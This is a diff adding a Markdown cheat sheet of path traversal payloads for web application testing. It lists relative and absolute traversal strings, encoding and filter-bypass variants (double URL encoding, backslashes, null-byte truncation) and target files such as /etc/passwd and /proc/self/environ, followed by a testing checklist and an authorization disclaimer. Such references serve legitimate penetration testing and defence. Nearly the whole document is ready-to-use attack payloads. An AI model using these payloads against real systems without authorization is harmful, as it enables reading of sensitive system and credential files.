@@ -1,0 +1,120 @@
+# Path Traversal Payloads Cheat Sheet
+
+A practical reference of common Path Traversal payloads, encoding variations, filtering bypass techniques, and testing considerations.
+
+## 1. Basic Traversal
+
+```text
+../../../etc/passwd
+../../../../etc/passwd
+../../../../../etc/passwd
+```
+
+**Windows:**
+```text
+..\..\..\Windows\win.ini
+../../../../Windows/win.ini
+```
+
+## 2. Absolute Paths
+
+```text
+/etc/passwd
+/etc/hosts
+```
+
+**Windows:**
+```text
+C:\Windows\win.ini
+C:/Windows/win.ini
+```
+
+## 3. Non-Recursive Filtering Bypass
+
+Useful when an application removes traversal sequences only once.
+
+```text
+....//....//....//etc/passwd
+....\/....\/....\/etc/passwd
+```
+
+## 4. URL-Encoding Variations
+
+```text
+..%2f..%2f..%2fetc/passwd
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
+..%252f..%252f..%252fetc/passwd
+%252e%252e%252f%252e%252e%252f%252e%252e%252fetc/passwd
+```
+
+**Note:** Double encoding depends on multiple decoding passes.
+
+## 5. Backslash Variations
+
+```text
+..\..\..\etc\passwd
+..%5c..%5c..%5cetc%5cpasswd
+%2e%2e%5c%2e%2e%5c%2e%2e%5cWindows%5cwin.ini
+```
+
+Backslash handling depends on the operating system and application.
+
+## 6. Traversal with Required Base Directory
+
+Illustrative examples when an application expects a specific base directory:
+
+```text
+/var/www/images/../../../etc/passwd
+/var/www/images/../../../../etc/passwd
+```
+
+## 7. Null-Byte Extension Bypass
+
+Legacy-specific technique:
+
+```text
+../../../etc/passwd%00.png
+```
+
+Only applicable to vulnerable legacy implementations that truncate filenames at null bytes.
+
+## 8. Common Target Files
+
+**Linux:**
+```text
+/etc/passwd
+/etc/hosts
+/proc/self/environ
+```
+
+**Windows:**
+```text
+C:\Windows\win.ini
+C:\Windows\System32\drivers\etc\hosts
+```
+
+## 9. Testing Checklist
+
+- [ ] Test basic relative traversal.
+- [ ] Check absolute path handling.
+- [ ] Test forward and backward slash handling.
+- [ ] Compare single and double URL encoding.
+- [ ] Check whether filtering is recursive.
+- [ ] Test base-directory restrictions.
+- [ ] Examine extension validation where relevant.
+- [ ] Record exact requests and responses.
+- [ ] Confirm file access before marking a payload successful.
+
+## Key Findings
+
+- Traversal behavior depends on input validation, decoding, normalization, and filesystem handling.
+- Encoding variations may behave differently across application layers.
+- Non-recursive filtering can leave traversal sequences exploitable.
+- A reflected payload does not prove successful file access.
+
+## Important Notes
+
+- No universal Path Traversal payload exists.
+- Change one variable at a time during testing.
+- Distinguish confirmed payloads from unverified alternatives.
+- Use these techniques only on systems you own or are explicitly authorized to test.
